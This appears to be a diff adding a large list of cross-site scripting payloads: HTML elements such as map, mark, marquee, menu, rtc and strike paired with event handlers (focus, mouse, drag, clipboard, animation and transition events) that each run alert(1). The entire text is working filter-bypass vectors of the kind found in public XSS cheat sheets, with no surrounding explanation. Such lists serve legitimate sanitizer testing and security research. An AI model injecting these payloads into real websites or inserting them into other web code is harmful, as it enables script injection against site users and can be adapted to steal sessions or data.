+<map id=x tabindex=1 ondeactivate=alert(1)></map><input id=y autofocus>
+<map id=x tabindex=1 onfocus=alert(1)></map>
+<map id=x tabindex=1 onfocusin=alert(1)></map>
+<map onbeforecopy="alert(1)" contenteditable>test</map>
+<map onbeforecut="alert(1)" contenteditable>test</map>
+<map onbeforepaste="alert(1)" contenteditable>test</map>
+<map onblur=alert(1) tabindex=1 id=x></map><input autofocus>
+<map onclick="alert(1)">test</map>
+<map oncontextmenu="alert(1)">test</map>
+<map oncopy="alert(1)" contenteditable>test</map>
+<map oncut="alert(1)" contenteditable>test</map>
+<map ondblclick="alert(1)">test</map>
+<map onfocusout=alert(1) tabindex=1 id=x></map><input autofocus>
+<map onkeydown="alert(1)" contenteditable>test</map>
+<map onkeypress="alert(1)" contenteditable>test</map>
+<map onkeyup="alert(1)" contenteditable>test</map>
+<map onmousedown="alert(1)">test</map>
+<map onmouseenter="alert(1)">test</map>
+<map onmouseleave="alert(1)">test</map>
+<map onmousemove="alert(1)">test</map>
+<map onmouseout="alert(1)">test</map>
+<map onmouseover="alert(1)">test</map>
+<map onmouseup="alert(1)">test</map>
+<map onpaste="alert(1)" contenteditable>test</map>
+<mark draggable="true" ondrag="alert(1)">test</mark>
+<mark draggable="true" ondragend="alert(1)">test</mark>
+<mark draggable="true" ondragenter="alert(1)">test</mark>
+<mark draggable="true" ondragleave="alert(1)">test</mark>
+<mark draggable="true" ondragstart="alert(1)">test</mark>
+<mark id=x tabindex=1 onactivate=alert(1)></mark>
+<mark id=x tabindex=1 onbeforeactivate=alert(1)></mark>
+<mark id=x tabindex=1 onbeforedeactivate=alert(1)></mark><input autofocus>
+<mark id=x tabindex=1 ondeactivate=alert(1)></mark><input id=y autofocus>
+<mark id=x tabindex=1 onfocus=alert(1)></mark>
+<mark id=x tabindex=1 onfocusin=alert(1)></mark>
+<mark onbeforecopy="alert(1)" contenteditable>test</mark>
+<mark onbeforecut="alert(1)" contenteditable>test</mark>
+<mark onbeforepaste="alert(1)" contenteditable>test</mark>
+<mark onblur=alert(1) tabindex=1 id=x></mark><input autofocus>
+<mark onclick="alert(1)">test</mark>
+<mark oncontextmenu="alert(1)">test</mark>
+<mark oncopy="alert(1)" contenteditable>test</mark>
+<mark oncut="alert(1)" contenteditable>test</mark>
+<mark ondblclick="alert(1)">test</mark>
+<mark onfocusout=alert(1) tabindex=1 id=x></mark><input autofocus>
+<mark onkeydown="alert(1)" contenteditable>test</mark>
+<mark onkeypress="alert(1)" contenteditable>test</mark>
+<mark onkeyup="alert(1)" contenteditable>test</mark>
+<mark onmousedown="alert(1)">test</mark>
+<mark onmouseenter="alert(1)">test</mark>
+<mark onmouseleave="alert(1)">test</mark>
+<mark onmousemove="alert(1)">test</mark>
+<mark onmouseout="alert(1)">test</mark>
+<mark onmouseover="alert(1)">test</mark>
+<mark onmouseup="alert(1)">test</mark>
+<mark onpaste="alert(1)" contenteditable>test</mark>
+<marquee draggable="true" ondrag="alert(1)">test</marquee>
+<marquee draggable="true" ondragend="alert(1)">test</marquee>
+<marquee draggable="true" ondragenter="alert(1)">test</marquee>
+<marquee draggable="true" ondragleave="alert(1)">test</marquee>
+<marquee draggable="true" ondragstart="alert(1)">test</marquee>
+<marquee id=x tabindex=1 onactivate=alert(1)></marquee>
+<marquee id=x tabindex=1 onbeforeactivate=alert(1)></marquee>
+<marquee id=x tabindex=1 onbeforedeactivate=alert(1)></marquee><input autofocus>
+<marquee id=x tabindex=1 ondeactivate=alert(1)></marquee><input id=y autofocus>
+<marquee id=x tabindex=1 onfocus=alert(1)></marquee>
+<marquee id=x tabindex=1 onfocusin=alert(1)></marquee>
+<marquee onbeforecopy="alert(1)" contenteditable>test</marquee>
+<marquee onbeforecut="alert(1)" contenteditable>test</marquee>
+<marquee onbeforepaste="alert(1)" contenteditable>test</marquee>
+<marquee onblur=alert(1) tabindex=1 id=x></marquee><input autofocus>
+<marquee onclick="alert(1)">test</marquee>
+<marquee oncontextmenu="alert(1)">test</marquee>
+<marquee oncopy="alert(1)" contenteditable>test</marquee>
+<marquee oncut="alert(1)" contenteditable>test</marquee>
+<marquee ondblclick="alert(1)">test</marquee>
+<marquee onfocusout=alert(1) tabindex=1 id=x></marquee><input autofocus>
+<marquee onkeydown="alert(1)" contenteditable>test</marquee>
+<marquee onkeypress="alert(1)" contenteditable>test</marquee>
+<marquee onkeyup="alert(1)" contenteditable>test</marquee>
+<marquee onmousedown="alert(1)">test</marquee>
+<marquee onmouseenter="alert(1)">test</marquee>
+<marquee onmouseleave="alert(1)">test</marquee>
+<marquee onmousemove="alert(1)">test</marquee>
+<marquee onmouseout="alert(1)">test</marquee>
+<marquee onmouseover="alert(1)">test</marquee>
+<marquee onmouseup="alert(1)">test</marquee>
+<marquee onpaste="alert(1)" contenteditable>test</marquee>
+<marquee onstart=alert(1)>XSS</marquee>
+<marquee width=1 loop=1 onbounce=alert(1)>XSS</marquee>
+<marquee width=1 loop=1 onfinish=alert(1)>XSS</marquee>
+<menu draggable="true" ondrag="alert(1)">test</menu>
+<menu draggable="true" ondragend="alert(1)">test</menu>
+<menu draggable="true" ondragenter="alert(1)">test</menu>
+<menu draggable="true" ondragleave="alert(1)">test</menu>
+<menu draggable="true" ondragstart="alert(1)">test</menu>
+<menu id=x tabindex=1 onactivate=alert(1)></menu>
+<menu id=x tabindex=1 onbeforeactivate=alert(1)></menu>
+<menu id=x tabindex=1 onbeforedeactivate=alert(1)></menu><input autofocus>
+<menu id=x tabindex=1 ondeactivate=alert(1)></menu><input id=y autofocus>
+<menu onbeforecopy="alert(1)" contenteditable>test</menu>
+<menu onbeforecut="alert(1)" contenteditable>test</menu>
+<menu onbeforepaste="alert(1)" contenteditable>test</menu>
+<menu onblur=alert(1) tabindex=1 id=x></menu><input autofocus>
+<menu onclick="alert(1)">test</menu>
+<menu oncontextmenu="alert(1)">test</menu>
+<menu oncopy="alert(1)" contenteditable>test</menu>
+<menu oncut="alert(1)" contenteditable>test</menu>
+<menu ondblclick="alert(1)">test</menu>
+<menu onfocusout=alert(1) tabindex=1 id=x></menu><input autofocus>
+<menu onkeydown="alert(1)" contenteditable>test</menu>
+<menu onkeypress="alert(1)" contenteditable>test</menu>
+<menu onkeyup="alert(1)" contenteditable>test</menu>
+<menu onmousedown="alert(1)">test</menu>
+<menu onmouseenter="alert(1)">test</menu>
+<menu onmouseleave="alert(1)">test</menu>
+<menu onmousemove="alert(1)">test</menu>
+<menu onmouseout="alert(1)">test</menu>
+<menu onmouseover="alert(1)">test</menu>
+<menu onmouseup="alert(1)">test</menu>
+<menu onpaste="alert(1)" contenteditable>test</menu>
+<menuitem draggable="true" ondrag="alert(1)">test</menuitem>
+<menuitem draggable="true" ondragend="alert(1)">test</menuitem>
+<menuitem draggable="true" ondragenter="alert(1)">test</menuitem>
+<menuitem draggable="true" ondragleave="alert(1)">test</menuitem>
+<menuitem draggable="true" ondragstart="alert(1)">test</menuitem>
+<menuitem id=x tabindex=1 onactivate=alert(1)></menuitem>
+<menuitem id=x tabindex=1 onbeforeactivate=alert(1)></menuitem>
+<menuitem id=x tabindex=1 onbeforedeactivate=alert(1)></menuitem><input autofocus>
+<menuitem id=x tabindex=1 ondeactivate=alert(1)></menuitem><input id=y autofocus>
+<menuitem onblur=alert(1) tabindex=1 id=x></menuitem><input autofocus>
+<menuitem onfocusout=alert(1) tabindex=1 id=x></menuitem><input autofocus>
+<object data=/ onreadystatechange=alert(1)>
+<object onerror=alert(1) data=1 type=image/gif>
+<ol id=x tabindex=1 onfocus=alert(1)></ol>
+<ol id=x tabindex=1 onfocusin=alert(1)></ol>
+<optgroup draggable="true" ondrag="alert(1)">test</optgroup>
+<optgroup draggable="true" ondragend="alert(1)">test</optgroup>
+<optgroup draggable="true" ondragenter="alert(1)">test</optgroup>
+<optgroup draggable="true" ondragleave="alert(1)">test</optgroup>
+<optgroup draggable="true" ondragstart="alert(1)">test</optgroup>
+<optgroup onbeforecopy="alert(1)" contenteditable>test</optgroup>
+<optgroup onbeforecut="alert(1)" contenteditable>test</optgroup>
+<optgroup onbeforepaste="alert(1)" contenteditable>test</optgroup>
+<optgroup onclick="alert(1)">test</optgroup>
+<optgroup oncontextmenu="alert(1)">test</optgroup>
+<optgroup oncopy="alert(1)" contenteditable>test</optgroup>
+<optgroup oncut="alert(1)" contenteditable>test</optgroup>
+<optgroup ondblclick="alert(1)">test</optgroup>
+<optgroup onkeydown="alert(1)" contenteditable>test</optgroup>
+<optgroup onkeypress="alert(1)" contenteditable>test</optgroup>
+<optgroup onkeyup="alert(1)" contenteditable>test</optgroup>
+<optgroup onmousedown="alert(1)">test</optgroup>
+<optgroup onmouseenter="alert(1)">test</optgroup>
+<optgroup onmouseleave="alert(1)">test</optgroup>
+<optgroup onmousemove="alert(1)">test</optgroup>
+<optgroup onmouseout="alert(1)">test</optgroup>
+<optgroup onmouseover="alert(1)">test</optgroup>
+<optgroup onmouseup="alert(1)">test</optgroup>
+<optgroup onpaste="alert(1)" contenteditable>test</optgroup>
+<option id=x tabindex=1 onactivate=alert(1)></option>
+<option id=x tabindex=1 onbeforeactivate=alert(1)></option>
+<option id=x tabindex=1 onbeforedeactivate=alert(1)></option><input autofocus>
+<option id=x tabindex=1 ondeactivate=alert(1)></option><input id=y autofocus>
+<option onblur=alert(1) tabindex=1 id=x></option><input autofocus>
+<option onfocusout=alert(1) tabindex=1 id=x></option><input autofocus>
+<picture><source srcset="validimage.png"><image onloadend=alert(1)></picture>
+<picture><source srcset="validimage.png"><image onloadstart=alert(1)></picture>
+<picture><source srcset="validimage.png"><img onloadend=alert(1)></picture>
+<picture><source srcset="validimage.png"><img onloadstart=alert(1)></picture>
+<rtc draggable="true" ondrag="alert(1)">test</rtc>
+<rtc draggable="true" ondragend="alert(1)">test</rtc>
+<rtc draggable="true" ondragenter="alert(1)">test</rtc>
+<rtc draggable="true" ondragleave="alert(1)">test</rtc>
+<rtc draggable="true" ondragstart="alert(1)">test</rtc>
+<rtc id=x tabindex=1 onfocus=alert(1)></rtc>
+<rtc id=x tabindex=1 onfocusin=alert(1)></rtc>
+<rtc onbeforecopy="alert(1)" contenteditable>test</rtc>
+<rtc onbeforecut="alert(1)" contenteditable>test</rtc>
+<rtc onbeforepaste="alert(1)" contenteditable>test</rtc>
+<rtc onclick="alert(1)">test</rtc>
+<rtc oncontextmenu="alert(1)">test</rtc>
+<rtc oncopy="alert(1)" contenteditable>test</rtc>
+<rtc oncut="alert(1)" contenteditable>test</rtc>
+<rtc ondblclick="alert(1)">test</rtc>
+<rtc onkeydown="alert(1)" contenteditable>test</rtc>
+<rtc onkeypress="alert(1)" contenteditable>test</rtc>
+<rtc onkeyup="alert(1)" contenteditable>test</rtc>
+<rtc onmousedown="alert(1)">test</rtc>
+<rtc onmouseenter="alert(1)">test</rtc>
+<rtc onmouseleave="alert(1)">test</rtc>
+<rtc onmousemove="alert(1)">test</rtc>
+<rtc onmouseout="alert(1)">test</rtc>
+<rtc onmouseover="alert(1)">test</rtc>
+<rtc onmouseup="alert(1)">test</rtc>
+<rtc onpaste="alert(1)" contenteditable>test</rtc>
+<ruby id=x tabindex=1 onactivate=alert(1)></ruby>
+<ruby id=x tabindex=1 onbeforeactivate=alert(1)></ruby>
+<ruby id=x tabindex=1 onbeforedeactivate=alert(1)></ruby><input autofocus>
+<ruby id=x tabindex=1 ondeactivate=alert(1)></ruby><input id=y autofocus>
+<ruby onblur=alert(1) tabindex=1 id=x></ruby><input autofocus>
+<ruby onfocusout=alert(1) tabindex=1 id=x></ruby><input autofocus>
+<script onerror=alert(1) src=/></script>
+<script onload=alert(1) src=validjs.js></script>
+<script onreadystatechange=alert(1)></script>
+<select onchange=alert(1)><option>change me</option><option>XSS</option></select>
+<strike draggable="true" ondrag="alert(1)">test</strike>
+<strike draggable="true" ondragend="alert(1)">test</strike>
+<strike draggable="true" ondragenter="alert(1)">test</strike>
+<strike draggable="true" ondragleave="alert(1)">test</strike>
+<strike draggable="true" ondragstart="alert(1)">test</strike>
+<strike id=x tabindex=1 onfocus=alert(1)></strike>
+<strike id=x tabindex=1 onfocusin=alert(1)></strike>
+<strike onbeforecopy="alert(1)" contenteditable>test</strike>
+<strike onbeforecut="alert(1)" contenteditable>test</strike>
+<strike onbeforepaste="alert(1)" contenteditable>test</strike>
+<strike onclick="alert(1)">test</strike>
+<strike oncontextmenu="alert(1)">test</strike>
+<strike oncopy="alert(1)" contenteditable>test</strike>
+<strike oncut="alert(1)" contenteditable>test</strike>
+<strike ondblclick="alert(1)">test</strike>
+<strike onkeydown="alert(1)" contenteditable>test</strike>
+<strike onkeypress="alert(1)" contenteditable>test</strike>
+<strike onkeyup="alert(1)" contenteditable>test</strike>
+<strike onmousedown="alert(1)">test</strike>
+<strike onmouseenter="alert(1)">test</strike>
+<strike onmouseleave="alert(1)">test</strike>
+<strike onmousemove="alert(1)">test</strike>
+<strike onmouseout="alert(1)">test</strike>
+<strike onmouseover="alert(1)">test</strike>
+<strike onmouseup="alert(1)">test</strike>
+<strike onpaste="alert(1)" contenteditable>test</strike>
+<strong id=x tabindex=1 onactivate=alert(1)></strong>
+<strong id=x tabindex=1 onbeforeactivate=alert(1)></strong>
+<strong id=x tabindex=1 onbeforedeactivate=alert(1)></strong><input autofocus>
+<strong id=x tabindex=1 ondeactivate=alert(1)></strong><input id=y autofocus>
+<strong onblur=alert(1) tabindex=1 id=x></strong><input autofocus>
+<strong onfocusout=alert(1) tabindex=1 id=x></strong><input autofocus>
+<style onreadystatechange=alert(1)></style>
+<style>:target {color: red;}</style><a id=x style="transition:color 10s" ontransitioncancel=alert(1)></a>
+<style>:target {color: red;}</style><bdi id=x style="transition:color 10s" ontransitioncancel=alert(1)></bdi>
+<style>:target {color: red;}</style><code id=x style="transition:color 10s" ontransitioncancel=alert(1)></code>
+<style>:target {color: red;}</style><div id=x style="transition:color 10s" ontransitioncancel=alert(1)></div>
+<style>:target {color: red;}</style><frameset id=x style="transition:color 10s" ontransitioncancel=alert(1)></frameset>
+<style>:target {color: red;}</style><isindex id=x style="transition:color 10s" ontransitioncancel=alert(1)></isindex>
+<style>:target {color: red;}</style><keygen id=x style="transition:color 10s" ontransitioncancel=alert(1)></keygen>
+<style>:target {color: red;}</style><label id=x style="transition:color 10s" ontransitioncancel=alert(1)></label>
+<style>:target {color: red;}</style><legend id=x style="transition:color 10s" ontransitioncancel=alert(1)></legend>
+<style>:target {color: red;}</style><li id=x style="transition:color 10s" ontransitioncancel=alert(1)></li>
+<style>:target {color: red;}</style><link id=x style="transition:color 10s" ontransitioncancel=alert(1)></link>
+<style>:target {color: red;}</style><listing id=x style="transition:color 10s" ontransitioncancel=alert(1)></listing>
+<style>:target {color: red;}</style><main id=x style="transition:color 10s" ontransitioncancel=alert(1)></main>
+<style>:target {color: red;}</style><map id=x style="transition:color 10s" ontransitioncancel=alert(1)></map>
+<style>:target {color: red;}</style><mark id=x style="transition:color 10s" ontransitioncancel=alert(1)></mark>
+<style>:target {color: red;}</style><marquee id=x style="transition:color 10s" ontransitioncancel=alert(1)></marquee>
+<style>:target {color: red;}</style><menu id=x style="transition:color 10s" ontransitioncancel=alert(1)></menu>
+<style>:target {color: red;}</style><menuitem id=x style="transition:color 10s" ontransitioncancel=alert(1)></menuitem>
+<style>:target {color: red;}</style><option id=x style="transition:color 10s" ontransitioncancel=alert(1)></option>
+<style>:target {color: red;}</style><ruby id=x style="transition:color 10s" ontransitioncancel=alert(1)></ruby>
+<style>:target {color: red;}</style><strong id=x style="transition:color 10s" ontransitioncancel=alert(1)></strong>
+<style>:target {color: red;}</style><thead id=x style="transition:color 10s" ontransitioncancel=alert(1)></thead>
+<style>:target {color:red;}</style><a id=x style="transition:color 1s" ontransitionend=alert(1)></a>
+<style>:target {color:red;}</style><bdi id=x style="transition:color 1s" ontransitionend=alert(1)></bdi>
+<style>:target {color:red;}</style><code id=x style="transition:color 1s" ontransitionend=alert(1)></code>
+<style>:target {color:red;}</style><div id=x style="transition:color 1s" ontransitionend=alert(1)></div>
+<style>:target {color:red;}</style><frameset id=x style="transition:color 1s" ontransitionend=alert(1)></frameset>
+<style>:target {color:red;}</style><isindex id=x style="transition:color 1s" ontransitionend=alert(1)></isindex>
+<style>:target {color:red;}</style><keygen id=x style="transition:color 1s" ontransitionend=alert(1)></keygen>
+<style>:target {color:red;}</style><label id=x style="transition:color 1s" ontransitionend=alert(1)></label>
+<style>:target {color:red;}</style><legend id=x style="transition:color 1s" ontransitionend=alert(1)></legend>
+<style>:target {color:red;}</style><li id=x style="transition:color 1s" ontransitionend=alert(1)></li>
+<style>:target {color:red;}</style><link id=x style="transition:color 1s" ontransitionend=alert(1)></link>
+<style>:target {color:red;}</style><listing id=x style="transition:color 1s" ontransitionend=alert(1)></listing>
+<style>:target {color:red;}</style><main id=x style="transition:color 1s" ontransitionend=alert(1)></main>
+<style>:target {color:red;}</style><map id=x style="transition:color 1s" ontransitionend=alert(1)></map>
+<style>:target {color:red;}</style><mark id=x style="transition:color 1s" ontransitionend=alert(1)></mark>
+<style>:target {color:red;}</style><marquee id=x style="transition:color 1s" ontransitionend=alert(1)></marquee>
+<style>:target {color:red;}</style><menu id=x style="transition:color 1s" ontransitionend=alert(1)></menu>
+<style>:target {color:red;}</style><optgroup id=x style="transition:color 1s" ontransitionend=alert(1)></optgroup>
+<style>:target {color:red;}</style><rtc id=x style="transition:color 1s" ontransitionend=alert(1)></rtc>
+<style>:target {color:red;}</style><strike id=x style="transition:color 1s" ontransitionend=alert(1)></strike>
+<style>:target {color:red;}</style><th id=x style="transition:color 1s" ontransitionend=alert(1)></th>
+<style>:target {transform: rotate(180deg);}</style><a id=x style="transition:transform 2s" ontransitionrun=alert(1)></a>
+<style>:target {transform: rotate(180deg);}</style><bdi id=x style="transition:transform 2s" ontransitionrun=alert(1)></bdi>
+<style>:target {transform: rotate(180deg);}</style><code id=x style="transition:transform 2s" ontransitionrun=alert(1)></code>
+<style>:target {transform: rotate(180deg);}</style><div id=x style="transition:transform 2s" ontransitionrun=alert(1)></div>
+<style>:target {transform: rotate(180deg);}</style><frameset id=x style="transition:transform 2s" ontransitionrun=alert(1)></frameset>
+<style>:target {transform: rotate(180deg);}</style><isindex id=x style="transition:transform 2s" ontransitionrun=alert(1)></isindex>
+<style>:target {transform: rotate(180deg);}</style><keygen id=x style="transition:transform 2s" ontransitionrun=alert(1)></keygen>
+<style>:target {transform: rotate(180deg);}</style><label id=x style="transition:transform 2s" ontransitionrun=alert(1)></label>
+<style>:target {transform: rotate(180deg);}</style><legend id=x style="transition:transform 2s" ontransitionrun=alert(1)></legend>
+<style>:target {transform: rotate(180deg);}</style><li id=x style="transition:transform 2s" ontransitionrun=alert(1)></li>
+<style>:target {transform: rotate(180deg);}</style><link id=x style="transition:transform 2s" ontransitionrun=alert(1)></link>
+<style>:target {transform: rotate(180deg);}</style><listing id=x style="transition:transform 2s" ontransitionrun=alert(1)></listing>
+<style>:target {transform: rotate(180deg);}</style><main id=x style="transition:transform 2s" ontransitionrun=alert(1)></main>
+<style>:target {transform: rotate(180deg);}</style><map id=x style="transition:transform 2s" ontransitionrun=alert(1)></map>
+<style>:target {transform: rotate(180deg);}</style><mark id=x style="transition:transform 2s" ontransitionrun=alert(1)></mark>
+<style>:target {transform: rotate(180deg);}</style><marquee id=x style="transition:transform 2s" ontransitionrun=alert(1)></marquee>
+<style>:target {transform: rotate(180deg);}</style><menu id=x style="transition:transform 2s" ontransitionrun=alert(1)></menu>
+<style>:target {transform: rotate(180deg);}</style><menuitem id=x style="transition:transform 2s" ontransitionrun=alert(1)></menuitem>
+<style>:target {transform: rotate(180deg);}</style><option id=x style="transition:transform 2s" ontransitionrun=alert(1)></option>
+<style>:target {transform: rotate(180deg);}</style><ruby id=x style="transition:transform 2s" ontransitionrun=alert(1)></ruby>
+<style>:target {transform: rotate(180deg);}</style><strong id=x style="transition:transform 2s" ontransitionrun=alert(1)></strong>
+<style>:target {transform: rotate(180deg);}</style><thead id=x style="transition:transform 2s" ontransitionrun=alert(1)></thead>
+<style>@keyframes slidein {}</style><a style="animation-duration:1s;animation-name:slidein;animation-iteration-count:2" onanimationiteration="alert(1)"></a>
+<style>@keyframes slidein {}</style><bdi style="animation-duration:1s;animation-name:slidein;animation-iteration-count:2" onanimationiteration="alert(1)"></bdi>
+<style>@keyframes slidein {}</style><code style="animation-duration:1s;animation-name:slidein;animation-iteration-count:2" onanimationiteration="alert(1)"></code>
+<style>@keyframes slidein {}</style><div style="animation-duration:1s;animation-name:slidein;animation-iteration-count:2" onanimationiteration="alert(1)"></div>
+<style>@keyframes slidein {}</style><frameset style="animation-duration:1s;animation-name:slidein;animation-iteration-count:2" onanimationiteration="alert(1)"></frameset>
+<style>@keyframes slidein {}</style><isindex style="animation-duration:1s;animation-name:slidein;animation-iteration-count:2" onanimationiteration="alert(1)"></isindex>
+<style>@keyframes slidein {}</style><keygen style="animation-duration:1s;animation-name:slidein;animation-iteration-count:2" onanimationiteration="alert(1)"></keygen>
+<style>@keyframes slidein {}</style><label style="animation-duration:1s;animation-name:slidein;animation-iteration-count:2" onanimationiteration="alert(1)"></label>
+<style>@keyframes slidein {}</style><legend style="animation-duration:1s;animation-name:slidein;animation-iteration-count:2" onanimationiteration="alert(1)"></legend>
+<style>@keyframes slidein {}</style><li style="animation-duration:1s;animation-name:slidein;animation-iteration-count:2" onanimationiteration="alert(1)"></li>
+<style>@keyframes slidein {}</style><link style="animation-duration:1s;animation-name:slidein;animation-iteration-count:2" onanimationiteration="alert(1)"></link>
+<style>@keyframes slidein {}</style><listing style="animation-duration:1s;animation-name:slidein;animation-iteration-count:2" onanimationiteration="alert(1)"></listing>
+<style>@keyframes slidein {}</style><main style="animation-duration:1s;animation-name:slidein;animation-iteration-count:2" onanimationiteration="alert(1)"></main>
+<style>@keyframes slidein {}</style><map style="animation-duration:1s;animation-name:slidein;animation-iteration-count:2" onanimationiteration="alert(1)"></map>
+<style>@keyframes slidein {}</style><mark style="animation-duration:1s;animation-name:slidein;animation-iteration-count:2" onanimationiteration="alert(1)"></mark>
+<style>@keyframes slidein {}</style><marquee style="animation-duration:1s;animation-name:slidein;animation-iteration-count:2" onanimationiteration="alert(1)"></marquee>
+<style>@keyframes slidein {}</style><menu style="animation-duration:1s;animation-name:slidein;animation-iteration-count:2" onanimationiteration="alert(1)"></menu>
+<style>@keyframes slidein {}</style><menuitem style="animation-duration:1s;animation-name:slidein;animation-iteration-count:2" onanimationiteration="alert(1)"></menuitem>
+<style>@keyframes slidein {}</style><option style="animation-duration:1s;animation-name:slidein;animation-iteration-count:2" onanimationiteration="alert(1)"></option>
+<style>@keyframes slidein {}</style><ruby style="animation-duration:1s;animation-name:slidein;animation-iteration-count:2" onanimationiteration="alert(1)"></ruby>
+<style>@keyframes slidein {}</style><strong style="animation-duration:1s;animation-name:slidein;animation-iteration-count:2" onanimationiteration="alert(1)"></strong>
+<style>@keyframes slidein {}</style><thead style="animation-duration:1s;animation-name:slidein;animation-iteration-count:2" onanimationiteration="alert(1)"></thead>
+<style>@keyframes x{from {left:0;}to {left: 1000px;}}:target {animation:10s ease-in-out 0s 1 x;}</style><a id=x style="position:absolute;" onanimationcancel="alert(1)"></a>
+<style>@keyframes x{from {left:0;}to {left: 1000px;}}:target {animation:10s ease-in-out 0s 1 x;}</style><bdi id=x style="position:absolute;" onanimationcancel="alert(1)"></bdi>
+<style>@keyframes x{from {left:0;}to {left: 1000px;}}:target {animation:10s ease-in-out 0s 1 x;}</style><code id=x style="position:absolute;" onanimationcancel="alert(1)"></code>
+<style>@keyframes x{from {left:0;}to {left: 1000px;}}:target {animation:10s ease-in-out 0s 1 x;}</style><div id=x style="position:absolute;" onanimationcancel="alert(1)"></div>
+<style>@keyframes x{from {left:0;}to {left: 1000px;}}:target {animation:10s ease-in-out 0s 1 x;}</style><frameset id=x style="position:absolute;" onanimationcancel="alert(1)"></frameset>
+<style>@keyframes x{from {left:0;}to {left: 1000px;}}:target {animation:10s ease-in-out 0s 1 x;}</style><isindex id=x style="position:absolute;" onanimationcancel="alert(1)"></isindex>
+<style>@keyframes x{from {left:0;}to {left: 1000px;}}:target {animation:10s ease-in-out 0s 1 x;}</style><keygen id=x style="position:absolute;" onanimationcancel="alert(1)"></keygen>
+<style>@keyframes x{from {left:0;}to {left: 1000px;}}:target {animation:10s ease-in-out 0s 1 x;}</style><label id=x style="position:absolute;" onanimationcancel="alert(1)"></label>
+<style>@keyframes x{from {left:0;}to {left: 1000px;}}:target {animation:10s ease-in-out 0s 1 x;}</style><legend id=x style="position:absolute;" onanimationcancel="alert(1)"></legend>
+<style>@keyframes x{from {left:0;}to {left: 1000px;}}:target {animation:10s ease-in-out 0s 1 x;}</style><li id=x style="position:absolute;" onanimationcancel="alert(1)"></li>
+<style>@keyframes x{from {left:0;}to {left: 1000px;}}:target {animation:10s ease-in-out 0s 1 x;}</style><link id=x style="position:absolute;" onanimationcancel="alert(1)"></link>
+<style>@keyframes x{from {left:0;}to {left: 1000px;}}:target {animation:10s ease-in-out 0s 1 x;}</style><listing id=x style="position:absolute;" onanimationcancel="alert(1)"></listing>
+<style>@keyframes x{from {left:0;}to {left: 1000px;}}:target {animation:10s ease-in-out 0s 1 x;}</style><main id=x style="position:absolute;" onanimationcancel="alert(1)"></main>
+<style>@keyframes x{from {left:0;}to {left: 1000px;}}:target {animation:10s ease-in-out 0s 1 x;}</style><map id=x style="position:absolute;" onanimationcancel="alert(1)"></map>
+<style>@keyframes x{from {left:0;}to {left: 1000px;}}:target {animation:10s ease-in-out 0s 1 x;}</style><mark id=x style="position:absolute;" onanimationcancel="alert(1)"></mark>
+<style>@keyframes x{from {left:0;}to {left: 1000px;}}:target {animation:10s ease-in-out 0s 1 x;}</style><marquee id=x style="position:absolute;" onanimationcancel="alert(1)"></marquee>
+<style>@keyframes x{from {left:0;}to {left: 1000px;}}:target {animation:10s ease-in-out 0s 1 x;}</style><menu id=x style="position:absolute;" onanimationcancel="alert(1)"></menu>
+<style>@keyframes x{from {left:0;}to {left: 1000px;}}:target {animation:10s ease-in-out 0s 1 x;}</style><optgroup id=x style="position:absolute;" onanimationcancel="alert(1)"></optgroup>
+<style>@keyframes x{from {left:0;}to {left: 1000px;}}:target {animation:10s ease-in-out 0s 1 x;}</style><rtc id=x style="position:absolute;" onanimationcancel="alert(1)"></rtc>
+<style>@keyframes x{from {left:0;}to {left: 1000px;}}:target {animation:10s ease-in-out 0s 1 x;}</style><strike id=x style="position:absolute;" onanimationcancel="alert(1)"></strike>
+<style>@keyframes x{from {left:0;}to {left: 1000px;}}:target {animation:10s ease-in-out 0s 1 x;}</style><th id=x style="position:absolute;" onanimationcancel="alert(1)"></th>
+<style>@keyframes x{}</style><a style="animation-name:x" onanimationend="alert(1)"></a>
+<style>@keyframes x{}</style><a style="animation-name:x" onanimationstart="alert(1)"></a>
+<style>@keyframes x{}</style><bdi style="animation-name:x" onanimationend="alert(1)"></bdi>
+<style>@keyframes x{}</style><bdi style="animation-name:x" onanimationstart="alert(1)"></bdi>
+<style>@keyframes x{}</style><code style="animation-name:x" onanimationend="alert(1)"></code>
+<style>@keyframes x{}</style><code style="animation-name:x" onanimationstart="alert(1)"></code>
+<style>@keyframes x{}</style><div style="animation-name:x" onanimationend="alert(1)"></div>
+<style>@keyframes x{}</style><div style="animation-name:x" onanimationstart="alert(1)"></div>
+<style>@keyframes x{}</style><frameset style="animation-name:x" onanimationend="alert(1)"></frameset>
+<style>@keyframes x{}</style><frameset style="animation-name:x" onanimationstart="alert(1)"></frameset>
+<style>@keyframes x{}</style><isindex style="animation-name:x" onanimationend="alert(1)"></isindex>
+<style>@keyframes x{}</style><isindex style="animation-name:x" onanimationstart="alert(1)"></isindex>
+<style>@keyframes x{}</style><keygen style="animation-name:x" onanimationend="alert(1)"></keygen>
+<style>@keyframes x{}</style><keygen style="animation-name:x" onanimationstart="alert(1)"></keygen>
+<style>@keyframes x{}</style><label style="animation-name:x" onanimationend="alert(1)"></label>
+<style>@keyframes x{}</style><label style="animation-name:x" onanimationstart="alert(1)"></label>
+<style>@keyframes x{}</style><legend style="animation-name:x" onanimationend="alert(1)"></legend>
+<style>@keyframes x{}</style><legend style="animation-name:x" onanimationstart="alert(1)"></legend>
+<style>@keyframes x{}</style><li style="animation-name:x" onanimationend="alert(1)"></li>
+<style>@keyframes x{}</style><li style="animation-name:x" onanimationstart="alert(1)"></li>
+<style>@keyframes x{}</style><link style="animation-name:x" onanimationend="alert(1)"></link>
+<style>@keyframes x{}</style><link style="animation-name:x" onanimationstart="alert(1)"></link>
+<style>@keyframes x{}</style><listing style="animation-name:x" onanimationend="alert(1)"></listing>
+<style>@keyframes x{}</style><listing style="animation-name:x" onanimationstart="alert(1)"></listing>
+<style>@keyframes x{}</style><main style="animation-name:x" onanimationend="alert(1)"></main>
+<style>@keyframes x{}</style><main style="animation-name:x" onanimationstart="alert(1)"></main>
+<style>@keyframes x{}</style><map style="animation-name:x" onanimationend="alert(1)"></map>
+<style>@keyframes x{}</style><map style="animation-name:x" onanimationstart="alert(1)"></map>
+<style>@keyframes x{}</style><mark style="animation-name:x" onanimationend="alert(1)"></mark>
+<style>@keyframes x{}</style><mark style="animation-name:x" onanimationstart="alert(1)"></mark>
+<style>@keyframes x{}</style><marquee style="animation-name:x" onanimationend="alert(1)"></marquee>
+<style>@keyframes x{}</style><marquee style="animation-name:x" onanimationstart="alert(1)"></marquee>
+<style>@keyframes x{}</style><menu style="animation-name:x" onanimationend="alert(1)"></menu>
+<style>@keyframes x{}</style><menu style="animation-name:x" onanimationstart="alert(1)"></menu>
+<style>@keyframes x{}</style><menuitem style="animation-name:x" onanimationend="alert(1)"></menuitem>
